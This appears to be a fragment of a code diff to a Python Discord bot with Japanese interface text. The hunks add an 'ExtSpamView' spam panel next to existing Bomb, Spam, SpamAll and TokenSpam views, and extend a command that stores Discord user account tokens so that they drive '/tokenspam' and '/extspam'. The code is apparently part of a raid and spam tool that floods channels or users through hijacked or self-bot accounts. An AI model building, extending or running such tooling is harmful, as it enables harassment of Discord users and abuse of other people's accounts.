+    await panel(interaction, head, ExtSpamView(owner, mention))
 
 # ==============================
 # ユーザートークン
@@ -1805,7 +2149,7 @@ async def cmd_addusertoken(interaction: discord.Interaction, token: str, label: 
     save_cfg()
     await reply(interaction,
                 f"# ✅ **登録: {label}**\n👤 {me.get('username')}\n"
-                f"🧑 {len(c['usertokens'])}件\n-# 使うには `/tokenspam`")
+                f"🧑 {len(c['usertokens'])}件\n-# 使うには `/tokenspam` か `/extspam`")
 
 @tree.command(name="delusertoken", description="ユーザートークンを削除")
 @app_commands.allowed_installs(guilds=True, users=True)
@@ -1970,7 +2314,8 @@ async def on_ready():
     APP_ID = bot.application_id
     print(f"[ready] {bot.user} / app={APP_ID}")
     for m in (True, False):
-        for v in (BombView(0, m), SpamView(0, m), SpamAllView(0, m), TokenSpamView(0, m)):
+        for v in (BombView(0, m), SpamView(0, m), SpamAllView(0, m),
+                  TokenSpamView(0, m), ExtSpamView(0, m)):
             try:
                 bot.add_view(v)
             except Exception as e:
@@ -1993,6 +2338,8 @@ async def _slow_setup():
     try:
         synced = await tree.sync()
         print(f"[ready] 同期 {len(synced)}件")
+        for cmd in synced:
+            CMD_IDS[cmd.name] = cmd.id
     except Exception as e:
         print(f"[ready] 同期失敗: {type(e).__name__}: {e}")
 
